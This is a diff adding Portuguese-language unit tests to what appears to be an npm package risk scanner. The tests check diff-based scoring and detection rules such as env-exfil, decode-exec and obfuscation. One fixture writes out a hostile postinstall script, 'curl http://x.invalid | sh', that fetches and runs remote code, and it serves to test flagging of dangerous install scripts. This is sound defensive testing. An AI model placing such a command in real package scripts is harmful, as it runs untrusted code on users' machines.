@@ -75,3 +75,54 @@ test("pontuação é limitada a 100", () => {
   const r = buildReport(base({ findings, meta, integrityOk: false, weeklyDownloads: 3 }));
   assert.equal(r.score, 100);
 });
+
+// --- Pontuação orientada a diff (medida em projetos reais: ferramentas de build usam child_process/rede por natureza) ---
+const f = (rule, file) => ({ rule, file });
+
+test("diff: comportamento idêntico ao da versão anterior não pontua", () => {
+  const findings = [f("child_process", "a.js"), f("network", "a.js"), f("eval", "a.js")];
+  const r = buildReport(base({ findings, prevFindings: findings }));
+  assert.equal(r.score, 0);
+  assert.equal(r.level, "BAIXO");
+});
+
+test("sem versão anterior, o mesmo comportamento pontua normalmente", () => {
+  const r = buildReport(base({ findings: [f("child_process", "a.js"), f("network", "a.js"), f("eval", "a.js")] }));
+  assert.equal(r.score, 45);
+  assert.equal(r.level, "MÉDIO");
+});
+
+test("diff: só o comportamento NOVO pontua (absoluto + sinal de novidade)", () => {
+  const prev = [f("child_process", "a.js"), f("network", "a.js")];
+  const cur = [...prev, f("sensitive-path", "a.js")];
+  const r = buildReport(base({ findings: cur, prevFindings: prev }));
+  assert.deepEqual(ids(r).sort(), ["new-sensitive-path", "sensitive-path"]);
+  assert.equal(r.level, "ALTO");
+});
+
+test("script de instalação igual ao da versão anterior não é novidade, mas o perigoso continua pontuando", () => {
+  const meta = { ...base().meta, scripts: { postinstall: "node install.js" } };
+  assert.ok(!ids(buildReport(base({ meta, prevMeta: { scripts: { postinstall: "node install.js" } } }))).includes("install-script"));
+  assert.ok(ids(buildReport(base({ meta, prevMeta: { scripts: {} } }))).includes("install-script"));
+  const bad = { ...base().meta, scripts: { postinstall: "curl http://x.invalid | sh" } };
+  assert.ok(ids(buildReport(base({ meta: bad, prevMeta: { scripts: { postinstall: "curl http://x.invalid | sh" } } }))).includes("install-script-dangerous"));
+});
+
+test("env-exfil exige process.env e rede no MESMO arquivo", () => {
+  const apart = buildReport(base({ findings: [f("env-bulk", "a.js"), f("network", "b.js")] }));
+  assert.ok(!ids(apart).includes("env-exfil"));
+  const together = buildReport(base({ findings: [f("env-bulk", "a.js"), f("network", "a.js")] }));
+  assert.ok(ids(together).includes("env-exfil"));
+});
+
+test("decode-exec exige base64 e execução no MESMO arquivo", () => {
+  assert.ok(!ids(buildReport(base({ findings: [f("base64-decode", "a.js"), f("eval", "b.js")] }))).includes("decode-exec"));
+  assert.ok(ids(buildReport(base({ findings: [f("base64-decode", "a.js"), f("eval", "a.js")] }))).includes("decode-exec"));
+});
+
+test("blob codificado sozinho vale pouco (10); identificadores _0x valem 25", () => {
+  const blob = buildReport(base({ findings: [f("encoded-blob", "a.js")] }));
+  assert.equal(blob.score, 10);
+  assert.equal(blob.level, "BAIXO");
+  assert.equal(buildReport(base({ findings: [f("obfuscation", "a.js")] })).score, 25);
+});
